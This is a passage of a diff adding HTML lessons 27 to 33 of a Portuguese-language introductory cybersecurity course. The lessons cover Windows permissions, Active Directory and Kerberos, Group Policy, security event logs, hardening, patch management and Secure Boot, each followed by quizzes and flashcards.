+                                <button onclick="checkAnswer('Q27-Q1', 'D')">D) Desativar o Firewall</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q27-Q2">
+                            <p><strong>Q2:</strong> Qual componente do Windows é uma lista associada a cada arquivo que define quem (qual SID) pode fazer o quê (permissões)?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q27-Q2', 'A')">A) NTFS</button>
+                                <button onclick="checkAnswer('Q27-Q2', 'B')">B) ACL (Access Control List)</button>
+                                <button onclick="checkAnswer('Q27-Q2', 'C')">C) Security Group</button>
+                                <button onclick="checkAnswer('Q27-Q2', 'D')">D) Security Token</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q27-Q3">
+                            <p><strong>Q3:</strong> Qual o nome do identificador único no Windows que garante que o sistema reconheça um usuário ou grupo mesmo que seu nome seja alterado?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q27-Q3', 'A')">A) ACE</button>
+                                <button onclick="checkAnswer('Q27-Q3', 'B')">B) GUID</button>
+                                <button onclick="checkAnswer('Q27-Q3', 'C')">C) SID (Security Identifier)</button>
+                                <button onclick="checkAnswer('Q27-Q3', 'D')">D) GPO</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-27">
+                    <h3>🃏 Flashcards da Aula 27</h3>
+                    <div id="flashcard-container-27" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">UAC</div><div class="back"><em>User Account Control</em>; mecanismo de segurança que limita o token de administrador para tarefas diárias.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">ACL</div><div class="back"><em>Access Control List</em>; lista de permissões associada a um objeto no NTFS.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">SID</div><div class="back"><em>Security Identifier</em>; identificador único para usuários e grupos no Windows.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(26)">← Aula Anterior</button>
+                    <button onclick="showLesson(28)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-28" class="lesson-content">
+                <h2>💻 Aula 28/200: Active Directory – Conceitos Básicos</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno entenderá a importância e a estrutura do <strong>Active Directory (AD)</strong>, o serviço de diretório centralizado que gerencia a grande maioria das redes corporativas do Windows.</p>
+                </section>
+                <section id="content-28">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>O Active Directory (AD) é o serviço de diretório da Microsoft, o alvo número um em qualquer pentest interno.</p>
+
+                    <h4>1. O que é um Serviço de Diretório?</h4>
+                    <p>Armazena informações sobre usuários, computadores e recursos, gerenciando identidades, autenticação (quem você é) e autorização (o que você pode fazer) de forma centralizada.</p>
+
+                    <h4>2. Componentes Chave do Active Directory</h4>
+                    <ul>
+                        <li><strong>Domínio (Domain):</strong> O limite administrativo e de segurança.</li>
+                        <li><strong>Controlador de Domínio (DC):</strong> O servidor principal que armazena a cópia do banco de dados do AD (<strong>NTDS.dit</strong>) e lida com a autenticação. </li>
+                        <li><strong>Floresta (Forest):</strong> O limite de segurança mais alto; coleção de um ou mais Domínios.</li>
+                        <li><strong>Unidades Organizacionais (OUs):</strong> Contêineres para organizar objetos e aplicar <strong>Políticas de Grupo (GPOs)</strong>.</li>
+                    </ul>
+
+                    <h4>3. Autenticação (Kerberos)</h4>
+                    <p>O AD utiliza o protocolo <strong>Kerberos</strong>. O DC emite um <strong>Ticket de Concessão de Tickets (TGT)</strong>, que é usado para obter *Tickets* de acesso a serviços específicos.</p>
+                    <ul>
+                        <li><strong>Relevância para a Segurança:</strong> Ataques como <strong>Kerberoasting</strong> (explorações em contas de serviço) e <strong>Golden Ticket</strong> (falsificação do TGT para acesso irrestrito) são focos do <em>Red Team</em>.</li>
+                    </ul>
+                </section>
+                <section id="quiz-28">
+                    <h3>🧠 Quiz da Aula 28</h3>
+                    <div id="quiz-container-28" class="quiz-container">
+                        <div class="question" data-question-id="Q28-Q1">
+                            <p><strong>Q1:</strong> Qual componente do Active Directory armazena o banco de dados principal de contas de usuário (NTDS.dit) e lida com a autenticação?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q28-Q1', 'A')">A) Floresta</button>
+                                <button onclick="checkAnswer('Q28-Q1', 'B')">B) Unidade Organizacional (OU)</button>
+                                <button onclick="checkAnswer('Q28-Q1', 'C')">C) Controlador de Domínio (DC)</button>
+                                <button onclick="checkAnswer('Q28-Q1', 'D')">D) Domínio</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q28-Q2">
+                            <p><strong>Q2:</strong> Qual protocolo de autenticação o Active Directory utiliza por padrão?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q28-Q2', 'A')">A) NTLMv2</button>
+                                <button onclick="checkAnswer('Q28-Q2', 'B')">B) LDAP</button>
+                                <button onclick="checkAnswer('Q28-Q2', 'C')">C) RADIUS</button>
+                                <button onclick="checkAnswer('Q28-Q2', 'D')">D) Kerberos</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q28-Q3">
+                            <p><strong>Q3:</strong> Qual ataque de segurança explora a capacidade de falsificar um Ticket de Concessão de Tickets (TGT) para obter acesso irrestrito a um Domínio?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q28-Q3', 'A')">A) Pass-the-Hash</button>
+                                <button onclick="checkAnswer('Q28-Q3', 'B')">B) SQL Injection</button>
+                                <button onclick="checkAnswer('Q28-Q3', 'C')">C) Golden Ticket</button>
+                                <button onclick="checkAnswer('Q28-Q3', 'D')">D) ARP Spoofing</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-28">
+                    <h3>🃏 Flashcards da Aula 28</h3>
+                    <div id="flashcard-container-28" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Active Directory</div><div class="back">Serviço de diretório centralizado da Microsoft para gerenciamento de rede e autenticação.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Controlador de Domínio (DC)</div><div class="back">Servidor que armazena a base de dados do AD e autentica usuários.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Kerberos</div><div class="back">Protocolo de autenticação baseado em <em>tickets</em> usado pelo Active Directory.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(27)">← Aula Anterior</button>
+                    <button onclick="showLesson(29)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-29" class="lesson-content">
+                <h2>💻 Aula 29/200: Políticas de Segurança no Windows (GPO)</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno entenderá como as Políticas de Grupo (GPOs) são a principal ferramenta de "Endurecimento" (Hardening) e padronização de segurança em uma rede Windows.</p>
+                </section>
+                <section id="content-29">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>As <strong>Políticas de Grupo (GPOs)</strong> automatizam o Hardening e a padronização em ambientes Windows baseados em AD.</p>
+
+                    <h4>1. O que são Políticas de Grupo (GPOs)?</h4>
+                    <p>Uma <strong>GPO</strong> (<em>Group Policy Object</em>) é um conjunto de configurações de segurança aplicadas a usuários ou computadores em um Domínio.</p>
+                    <ul>
+                        <li><strong>Função:</strong> Impor regras de segurança (força de senha, restrições de software, configurações de Firewall).</li>
+                    </ul>
+
+                    <h4>2. Hierarquia e Prioridade da GPO</h4>
+                    <p>As GPOs são aplicadas seguindo a hierarquia que determina a prioridade das regras:</p>
+                    <p>$L \rightarrow S \rightarrow D \rightarrow OU$ (Local $\rightarrow$ Site $\rightarrow$ Domínio $\rightarrow$ Unidade Organizacional)</p>
+                    <ul>
+                        <li><strong>Regra de Ouro:</strong> As políticas aplicadas no nível da <strong>OU</strong> (Unidade Organizacional) <strong>sobrescrevem</strong> políticas conflitantes aplicadas no nível do Domínio ou Local (maior precedência).</li>
+                    </ul>
+
+                    <h4>3. Configurações de Segurança Comuns (Exemplos de Hardening)</h4>
+                    <ul>
+                        <li><strong>Bloqueio de Contas:</strong> Definir quantos logins errados bloqueiam uma conta (prevenção de Força Bruta).</li>
+                        <li><strong>Requisitos de Senha:</strong> Forçar o uso de caracteres complexos e tamanho mínimo.</li>
+                        <li><strong>Auditoria:</strong> Habilitar o registro de eventos críticos nos logs de segurança.</li>
+                    </ul>
+                </section>
+                <section id="quiz-29">
+                    <h3>🧠 Quiz da Aula 29</h3>
+                    <div id="quiz-container-29" class="quiz-container">
+                        <div class="question" data-question-id="Q29-Q1">
+                            <p><strong>Q1:</strong> Em um ambiente Active Directory, qual nível de GPO tem a <strong>maior precedência</strong> (sobrescreve os outros) ao aplicar configurações de segurança?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q29-Q1', 'A')">A) Local</button>
+                                <button onclick="checkAnswer('Q29-Q1', 'B')">B) Domínio</button>
+                                <button onclick="checkAnswer('Q29-Q1', 'C')">C) Site</button>
+                                <button onclick="checkAnswer('Q29-Q1', 'D')">D) Unidade Organizacional (OU)</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q29-Q2">
+                            <p><strong>Q2:</strong> Qual termo descreve o conjunto de configurações de segurança e operacionais aplicadas para impor regras como força de senha e restrições de software em uma rede Windows?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q29-Q2', 'A')">A) ACL</button>
+                                <button onclick="checkAnswer('Q29-Q2', 'B')">B) SID</button>
+                                <button onclick="checkAnswer('Q29-Q2', 'C')">C) GPO (Group Policy Object)</button>
+                                <button onclick="checkAnswer('Q29-Q2', 'D')">D) UAC</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q29-Q3">
+                            <p><strong>Q3:</strong> Qual dos exemplos a seguir é uma configuração essencial de "Hardening" que pode ser imposta por uma GPO?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q29-Q3', 'A')">A) Definir o papel de parede</button>
+                                <button onclick="checkAnswer('Q29-Q3', 'B')">B) Mudar a cor do mouse</button>
+                                <button onclick="checkAnswer('Q29-Q3', 'C')">C) Definir requisitos de força e expiração de senha</button>
+                                <button onclick="checkAnswer('Q29-Q3', 'D')">D) Mudar o nome do computador</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-29">
+                    <h3>🃏 Flashcards da Aula 29</h3>
+                    <div id="flashcard-container-29" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">GPO</div><div class="back"><em>Group Policy Object</em>; conjunto de regras de segurança e operacionais para redes Windows.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">GPO Precedência</div><div class="back">A hierarquia de aplicação de políticas: Local $\rightarrow$ Site $\rightarrow$ Domínio $\rightarrow$ OU.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">SYSVOL</div><div class="back">Pasta no Domínio Controller onde os arquivos físicos das Políticas de Grupo são armazenados.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(28)">← Aula Anterior</button>
+                    <button onclick="showLesson(30)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-30" class="lesson-content">
+                <h2>💻 Aula 30/200: Logs de Segurança no Windows</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno aprenderá a navegar e interpretar o Visualizador de Eventos do Windows, focando nos Logs de Segurança e Aplicativos, e entenderá os IDs de Evento mais relevantes para detecção de intrusão.</p>
+                </section>
+                <section id="content-30">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>Os logs são centralizados no <strong>Visualizador de Eventos</strong> (<em>Event Viewer</em>) no Windows.</p>
+
+                    <h4>1. Categorias de Logs do Windows</h4>
+                    <ul>
+                        <li><strong>Log de Segurança:</strong> Registra eventos relacionados à <strong>autenticação</strong> (logons bem-sucedidos e falhos) e alterações de política. É o log mais importante para um <em>Blue Team</em>.</li>
+                        <li><strong>Log de Aplicativos:</strong> Eventos gerados por softwares.</li>
+                        <li><strong>Log do Sistema:</strong> Eventos relacionados a componentes do sistema Windows.</li>
+                    </ul>
+
+                    <h4>2. IDs de Evento Críticos (Security ID)</h4>
+                    <p>Os profissionais de segurança se concentram nos <strong>IDs de Evento</strong>, códigos numéricos padronizados:</p>
+                    <table>
+                        <thead>
+                            <tr><th>ID de Evento (Exemplo)</th><th>Relevância de Segurança</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td><strong>4624</strong></td><td>Logon bem-sucedido. (Rastreamento)</td></tr>
+                            <tr><td><strong>4625</strong></td><td>Falha de Logon (senha incorreta). <strong>Indicador de Ataque de Força Bruta.</strong></td></tr>
+                            <tr><td><strong>4720</strong></td><td>Uma conta de usuário foi criada. (Detecção de *backdoor*)</td></tr>
+                        </tbody>
+                    </table>
+
+                    <h4>3. Análise de Logs para Detecção</h4>
+                    <p>O <em>Blue Team</em> usa ferramentas de <strong>SIEM</strong> (<em>Security Information and Event Management</em>) para coletar logs, filtrar ruídos e buscar padrões de IDs de Evento.</p>
+                    <p><strong>Configuração:</strong> É crucial garantir que logons bem-sucedidos e falhos sejam **auditados e registrados** via GPO.</p>
+                </section>
+                <section id="quiz-30">
+                    <h3>🧠 Quiz da Aula 30</h3>
+                    <div id="quiz-container-30" class="quiz-container">
+                        <div class="question" data-question-id="Q30-Q1">
+                            <p><strong>Q1:</strong> No Windows, qual ferramenta é usada para visualizar e gerenciar os Logs de Segurança e Aplicativos?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q30-Q1', 'A')">A) PowerShell ISE</button>
+                                <button onclick="checkAnswer('Q30-Q1', 'B')">B) Visualizador de Eventos (Event Viewer)</button>
+                                <button onclick="checkAnswer('Q30-Q1', 'C')">C) Registry Editor</button>
+                                <button onclick="checkAnswer('Q30-Q1', 'D')">D) Task Manager</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q30-Q2">
+                            <p><strong>Q2:</strong> Qual Log do Windows é o mais importante para um <em>Blue Team</em>, pois registra eventos de autenticação (logons) e alterações de política?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q30-Q2', 'A')">A) Log de Aplicativos</button>
+                                <button onclick="checkAnswer('Q30-Q2', 'B')">B) Log do Sistema</button>
+                                <button onclick="checkAnswer('Q30-Q2', 'C')">C) Log de Segurança</button>
+                                <button onclick="checkAnswer('Q30-Q2', 'D')">D) Log de Hardware</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q30-Q3">
+                            <p><strong>Q3:</strong> Em um cenário de detecção de intrusão, qual ID de Evento é um <strong>forte indicador</strong> de um ataque de Força Bruta ou varredura de senha?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q30-Q3', 'A')">A) 4624 (Logon Sucesso)</button>
+                                <button onclick="checkAnswer('Q30-Q3', 'B')">B) 4625 (Logon Falha)</button>
+                                <button onclick="checkAnswer('Q30-Q3', 'C')">C) 4720 (Conta Criada)</button>
+                                <button onclick="checkAnswer('Q30-Q3', 'D')">D) 1000 (Erro de Aplicativo)</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-30">
+                    <h3>🃏 Flashcards da Aula 30</h3>
+                    <div id="flashcard-container-30" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Visualizador de Eventos</div><div class="back">Ferramenta central do Windows para acessar Logs do sistema, segurança e aplicativos.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">SIEM</div><div class="back"><em>Security Information and Event Management</em>; ferramenta que agrega e analisa logs de múltiplas fontes.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">ID de Evento 4625</div><div class="back">Código numérico que indica uma falha de logon no Windows (indicador de Força Bruta).</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(29)">← Aula Anterior</button>
+                    <button onclick="showLesson(31)">Próxima Aula →</button>
+                </div>
+            </div>
+            
+            <div id="lesson-31" class="lesson-content">
+                <h2>💻 Aula 31/200: Endurecimento (Hardening) de Sistemas Operacionais</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno entenderá o processo de <em>Hardening</em> como uma estratégia fundamental de segurança, aplicando o Princípio do Menor Privilégio na prática.</p>
+                </section>
+                <section id="content-31">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p><strong>Hardening</strong> é o processo de proteger um sistema, reduzindo sua <strong>superfície de ataque</strong> – a soma de todas as vulnerabilidades exploráveis.</p>
+
+                    <h4>1. O Princípio do Menor Privilégio (PoLP)</h4>
+                    <ul>
+                        <li><strong>Definição:</strong> Usuários, programas ou processos devem ter apenas as permissões e recursos mínimos necessários para realizar sua função.</li>
+                        <li><strong>Prática:</strong> Não rodar serviços como <code>root</code> no Linux; usar o UAC no Windows.</li>
+                    </ul>
+
+                    <h4>2. Etapas Chave do Hardening</h4>
+                    <table>
+                        <thead>
+                            <tr><th>Etapa</th><th>Ação Principal</th><th>Foco de Segurança</th></tr>
+                        </thead>
+                        <tbody>
+                            <tr><td><strong>Remoção/Desativação</strong></td><td>Desinstalar software e desabilitar serviços <strong>não utilizados</strong> (ex: FTP).</td><td>Reduz a superfície de ataque.</td></tr>
+                            <tr><td><strong>Patches</strong></td><td>Garantir que o SO e todos os aplicativos estejam <strong>totalmente atualizados</strong>.</td><td>Corrige vulnerabilidades conhecidas (CVEs).</td></tr>
+                            <tr><td><strong>Firewall (Host)</strong></td><td>Configurar o Firewall local para <strong>negar por padrão</strong> e permitir apenas portas estritamente necessárias.</td><td>Contenção e proteção.</td></tr>
+                        </tbody>
+                    </table>
+
+                    <h4>3. Ferramentas e Benchmarks</h4>
+                    <ul>
+                        <li><strong>CIS Benchmarks:</strong> Diretrizes de configuração de segurança reconhecidas globalmente para auditoria de Hardening.</li>
+                        <li><strong>Ferramentas de Scanning:</strong> (Ex: Lynis, OpenSCAP) Auditam o sistema em busca de configurações inseguras.</li>
+                    </ul>
+                </section>
+                <section id="quiz-31">
+                    <h3>🧠 Quiz da Aula 31</h3>
+                    <div id="quiz-container-31" class="quiz-container">
+                        <div class="question" data-question-id="Q31-Q1">
+                            <p><strong>Q1:</strong> Qual termo descreve o processo de proteger um sistema, reduzindo a soma de todas as vulnerabilidades exploráveis?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q31-Q1', 'A')">A) Penetration Testing</button>
+                                <button onclick="checkAnswer('Q31-Q1', 'B')">B) Patch Management</button>
+                                <button onclick="checkAnswer('Q31-Q1', 'C')">C) Hardening (Endurecimento)</button>
+                                <button onclick="checkAnswer('Q31-Q1', 'D')">D) Threat Modeling</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q31-Q2">
+                            <p><strong>Q2:</strong> Qual princípio é a regra de ouro do <em>Hardening</em> e sugere que processos e usuários devem ter apenas as permissões estritamente necessárias?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q31-Q2', 'A')">A) Defense in Depth</button>
+                                <button onclick="checkAnswer('Q31-Q2', 'B')">B) Zero Trust</button>
+                                <button onclick="checkAnswer('Q31-Q2', 'C')">C) Princípio do Menor Privilégio (PoLP)</button>
+                                <button onclick="checkAnswer('Q31-Q2', 'D')">D) Need to Know</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q31-Q3">
+                            <p><strong>Q3:</strong> Em um <em>Hardening</em> de um servidor web, qual é uma medida crítica relacionada a serviços?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q31-Q3', 'A')">A) Instalar um novo tema</button>
+                                <button onclick="checkAnswer('Q31-Q3', 'B')">B) Desabilitar serviços e softwares não utilizados</button>
+                                <button onclick="checkAnswer('Q31-Q3', 'C')">C) Aumentar o tamanho da fonte</button>
+                                <button onclick="checkAnswer('Q31-Q3', 'D')">D) Alterar o nome do sistema</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-31">
+                    <h3>🃏 Flashcards da Aula 31</h3>
+                    <div id="flashcard-container-31" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Hardening</div><div class="back">Processo de proteger um sistema, reduzindo a superfície de ataque.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Superfície de Ataque</div><div class="back">A soma de todos os pontos (portas, serviços, softwares) onde um invasor pode tentar violar um sistema.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">CIS Benchmarks</div><div class="back">Diretrizes de configuração de segurança reconhecidas globalmente para auditoria de Hardening.</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(30)">← Aula Anterior</button>
+                    <button onclick="showLesson(32)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-32" class="lesson-content">
+                <h2>💻 Aula 32/200: Controle de Patches e Atualizações</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno entenderá que o <strong>Patch Management</strong> é o ponto de falha de segurança mais comum e aprenderá as fases para um ciclo eficaz de atualização em ambientes corporativos.</p>
+                </section>
+                <section id="content-32">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>O <strong>Patch Management</strong> é o processo de adquirir, testar e instalar correções de código (<em>patches</em>). A maioria das violações ocorre através de vulnerabilidades para as quais <strong>já existia uma correção</strong>.</p>
+
+                    <h4>1. O Ciclo de Vida do Patch</h4>
+                    <ol>
+                        <li><strong>Monitoramento e Aquisição:</strong> Identificar novos <em>patches</em>, muitas vezes acompanhados de um <strong>CVE</strong> (<em>Common Vulnerabilities and Exposures</em>).</li>
+                        <li><strong>Avaliação e Priorização:</strong> Patches críticos (como RCE) devem ter prioridade máxima.</li>
+                        <li><strong>Teste:</strong> Aplicar o <em>patch</em> em um ambiente de não produção (<em>staging</em>) para garantir que ele não quebre a funcionalidade.</li>
+                        <li><strong>Implantação e Verificação.</strong></li>
+                    </ol>
+
+                    <h4>2. Ferramentas de Gerenciamento de Patches</h4>
+                    <ul>
+                        <li><strong>Windows:</strong> <strong>WSUS</strong> (<em>Windows Server Update Services</em>) ou <strong>SCCM</strong>.</li>
+                        <li><strong>Linux:</strong> Ferramentas nativas como <strong>YUM/DNF</strong> ou <strong>APT</strong>.</li>
+                    </ul>
+
+                    <h4>3. Os Riscos de Segurança da Não Aplicação</h4>
+                    <ul>
+                        <li><strong>Tempo de Exposição:</strong> Aumenta a chance de ser explorado.</li>
+                        <li><strong>Wormability:</strong> Falhas que se espalham rapidamente (Ex: **EternalBlue**).</li>
+                    </ul>
+                    <p><strong>Lição:</strong> Todo Hardening é temporário sem um processo robusto de Patch Management.</p>
+                </section>
+                <section id="quiz-32">
+                    <h3>🧠 Quiz da Aula 32</h3>
+                    <div class="question" data-question-id="Q32-Q1">
+                        <p><strong>Q1:</strong> Qual termo é o identificador padrão usado para catalogar e descrever publicamente vulnerabilidades de software?</p>
+                        <div class="options">
+                            <button onclick="checkAnswer('Q32-Q1', 'A')">A) GPO</button>
+                            <button onclick="checkAnswer('Q32-Q1', 'B')">B) SID</button>
+                            <button onclick="checkAnswer('Q32-Q1', 'C')">C) CVE</button>
+                            <button onclick="checkAnswer('Q32-Q1', 'D')">D) LSASS</button>
+                        </div>
+                        <p class="feedback"></p>
+                    </div>
+                    <div class="question" data-question-id="Q32-Q2">
+                        <p><strong>Q2:</strong> Em qual fase do ciclo de Patch Management o patch deve ser aplicado em um ambiente de não produção para garantir que não cause problemas?</p>
+                        <div class="options">
+                            <button onclick="checkAnswer('Q32-Q2', 'A')">A) Aquisição</button>
+                            <button onclick="checkAnswer('Q32-Q2', 'B')">B) Priorização</button>
+                            <button onclick="checkAnswer('Q32-Q2', 'C')">C) Implantação</button>
+                            <button onclick="checkAnswer('Q32-Q2', 'D')">D) Teste</button>
+                        </div>
+                        <p class="feedback"></p>
+                    </div>
+                    <div class="question" data-question-id="Q32-Q3">
+                        <p><strong>Q3:</strong> No Windows, qual ferramenta é comumente usada para centralizar e controlar a implantação de atualizações Microsoft em uma rede corporativa?</p>
+                        <div class="options">
+                            <button onclick="checkAnswer('Q32-Q3', 'A')">A) Active Directory</button>
+                            <button onclick="checkAnswer('Q32-Q3', 'B')">B) WSUS ou SCCM</button>
+                            <button onclick="checkAnswer('Q32-Q3', 'C')">C) Event Viewer</button>
+                            <button onclick="checkAnswer('Q32-Q3', 'D')">D) UAC</button>
+                        </div>
+                        <p class="feedback"></p>
+                    </div>
+                </section>
+                <section id="flashcards-32">
+                    <h3>🃏 Flashcards da Aula 32</h3>
+                    <div id="flashcard-container-32" class="flashcard-container">
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">Patch Management</div><div class="back">Processo de aquisição, teste e instalação de correções de código (<em>patches</em>) para software.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">CVE</div><div class="back"><em>Common Vulnerabilities and Exposures</em>; identificador público de uma vulnerabilidade.</div></div>
+                        <div class="flashcard" onclick="flipCard(this)"><div class="front">EternalBlue</div><div class="back">Exploit famoso que permitiu a propagação rápida do WannaCry (o <em>patch</em> estava disponível).</div></div>
+                    </div>
+                </section>
+                <div class="lesson-nav">
+                    <button onclick="showLesson(31)">← Aula Anterior</button>
+                    <button onclick="showLesson(33)">Próxima Aula →</button>
+                </div>
+            </div>
+
+            <div id="lesson-33" class="lesson-content">
+                <h2>💻 Aula 33/200: Bota Segura e BIOS/UEFI</h2>
+                <section>
+                    <h3>Objetivo da Aula</h3>
+                    <p>O aluno entenderá a ameaça de <em>bootkits</em> e aprenderá a proteger o processo de inicialização do sistema, usando senhas de <em>firmware</em> e o <strong>Secure Boot</strong>.</p>
+                </section>
+                <section id="content-33">
+                    <h3>📝 Conteúdo Detalhado</h3>
+                    <p>O processo de inicialização é a primeira e mais vulnerável parte de um sistema. Um <em>malware</em> que se instala aqui (<strong>bootkit</strong>) pode assumir o controle antes que o SO e suas defesas sejam carregados.</p>
+
+                    <h4>1. A Ameaça de Bootkits</h4>
+                    <ul>
+                        <li><strong>Bootkit:</strong> <em>Malware</em> que infecta o MBR (<em>Master Boot Record</em>) ou o *firmware* <strong>UEFI</strong>.</li>
+                        <li><strong>Vantagem do Atacante:</strong> Opera em um nível tão baixo que é invisível para a maioria dos *softwares* antivírus.</li>
+                    </ul>
+
+                    <h4>2. Proteção de Hardware: BIOS e UEFI</h4>
+                    <ul>
+                        <li><strong>BIOS/UEFI:</strong> O primeiro software a ser carregado.</li>
+                        <li><strong>Hardening:</strong> Configurar uma <strong>Senha de Firmware</strong> impede que um atacante altere a ordem de *boot* (ex: para iniciar um sistema *live* a partir de um USB).</li>
+                    </ul>
+
+                    <h4>3. O Secure Boot (Inicialização Segura)</h4>
+                    <ul>
+                        <li><strong>Secure Boot:</strong> Funcionalidade da **UEFI** para combater *bootkits* e *rootkits*.</li>
+                        <li><strong>Funcionamento:</strong> Verifica se o carregador de *boot* e o Kernel do SO são assinados por uma <strong>chave criptográfica confiável</strong>. Se a assinatura for inválida (modificada por <em>malware</em>), o sistema se recusa a carregar.</li>
+                    </ul>
+                </section>
+                <section id="quiz-33">
+                    <h3>🧠 Quiz da Aula 33</h3>
+                    <div id="quiz-container-33" class="quiz-container">
+                        <div class="question" data-question-id="Q33-Q1">
+                            <p><strong>Q1:</strong> Qual tipo de <em>malware</em> é especificamente projetado para infectar o MBR ou o <em>firmware</em> UEFI e carregar antes do sistema operacional?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q33-Q1', 'A')">A) Ransomware</button>
+                                <button onclick="checkAnswer('Q33-Q1', 'B')">B) Spyware</button>
+                                <button onclick="checkAnswer('Q33-Q1', 'C')">C) Trojan</button>
+                                <button onclick="checkAnswer('Q33-Q1', 'D')">D) Bootkit</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q33-Q2">
+                            <p><strong>Q2:</strong> Qual funcionalidade da UEFI verifica se o carregador de <em>boot</em> possui uma assinatura criptográfica confiável, prevenindo a execução de <em>bootkits</em>?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q33-Q2', 'A')">A) Password Manager</button>
+                                <button onclick="checkAnswer('Q33-Q2', 'B')">B) Device Guard</button>
+                                <button onclick="checkAnswer('Q33-Q2', 'C')">C) Secure Boot</button>
+                                <button onclick="checkAnswer('Q33-Q2', 'D')">D) BitLocker</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                        <div class="question" data-question-id="Q33-Q3">
+                            <p><strong>Q3:</strong> Qual medida de <em>Hardening</em> impede um atacante de alterar a ordem de <em>boot</em> para inicializar um sistema operacional malicioso a partir de um USB?</p>
+                            <div class="options">
+                                <button onclick="checkAnswer('Q33-Q3', 'A')">A) Configurar uma senha no Firmware (BIOS/UEFI)</button>
+                                <button onclick="checkAnswer('Q33-Q3', 'B')">B) Desinstalar o navegador</button>
+                                <button onclick="checkAnswer('Q33-Q3', 'C')">C) Alterar o papel de parede</button>
+                                <button onclick="checkAnswer('Q33-Q3', 'D')">D) Desabilitar o UAC</button>
+                            </div>
+                            <p class="feedback"></p>
+                        </div>
+                    </div>
+                </section>
+                <section id="flashcards-33">
+                    <h3>🃏 Flashcards da Aula 33</h3>
+                    <div id="flashcard-container-33" class="flashcard-container">
